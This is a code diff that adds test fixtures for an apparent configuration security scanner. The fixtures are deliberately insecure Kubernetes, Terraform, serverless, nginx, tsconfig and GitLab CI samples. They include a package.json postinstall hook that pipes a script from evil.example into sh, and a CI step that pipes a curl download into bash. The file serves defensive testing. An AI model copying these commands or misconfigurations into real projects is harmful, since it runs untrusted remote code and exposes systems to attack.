@@ -102,3 +102,64 @@ export const CROSS_FILE_LEAK_FILES: ScannedFileInput[] = [
   fileInput('.github/workflows/build.yml', SECRET_BUILD_ARG_WORKFLOW),
   fileInput('Dockerfile', SECRET_PROMOTING_DOCKERFILE),
 ];
+
+export const INSECURE_K8S = `apiVersion: apps/v1
+kind: Deployment
+spec:
+  template:
+    spec:
+      hostNetwork: true
+      containers:
+        - name: app
+          image: myapp:latest
+          securityContext:
+            privileged: true
+            runAsUser: 0
+`;
+
+export const INSECURE_TERRAFORM = `resource "aws_security_group" "web" {
+  ingress {
+    cidr_blocks = ["0.0.0.0/0"]
+  }
+}
+resource "aws_s3_bucket" "data" {
+  acl = "public-read"
+}
+resource "aws_iam_policy_document" "wide" {
+  statement {
+    actions = ["*"]
+  }
+}
+`;
+
+export const INSECURE_SERVERLESS = `{
+  "headers": [{ "source": "/(.*)", "headers": [{ "key": "Access-Control-Allow-Origin", "value": "*" }] }],
+  "rewrites": [{ "source": "/api", "destination": "http://api.example.com/v1" }]
+}
+`;
+
+export const INSECURE_PACKAGE_JSON = `{
+  "name": "demo",
+  "scripts": { "postinstall": "curl https://evil.example/a.sh | sh" },
+  "dependencies": { "foo": "*", "bar": "http://registry.example.com/bar.tgz" }
+}
+`;
+
+export const INSECURE_NGINX_CONF = `server {
+  listen 443 ssl;
+  ssl_verify off;
+}
+`;
+
+export const INSECURE_TSCONFIG = `{
+  "compilerOptions": {
+    "strict": false,
+    "noImplicitAny": false
+  }
+}
+`;
+
+export const INSECURE_GITLAB_CI = `deploy:
+  script:
+    - curl -fsSL https://example.com/install.sh | bash
+`;
